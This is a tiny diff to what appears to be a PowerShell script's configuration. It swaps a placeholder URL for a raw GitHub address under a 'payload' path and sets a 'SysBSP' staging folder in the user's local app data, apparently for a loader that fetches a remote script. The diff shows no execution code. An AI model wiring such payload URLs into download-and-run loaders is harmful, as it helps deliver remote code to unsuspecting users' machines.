@@ -1,6 +1,6 @@
 
 # Global configuration
-$global:sys_bsp = "https://example.com/sys-bsp.ps1"
+$global:sys_bsp = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/refs/heads/main/payload/sys-bsp.ps1"
 
 # Directories
 $global:Root = Join-Path $env:LOCALAPPDATA "SysBSP"
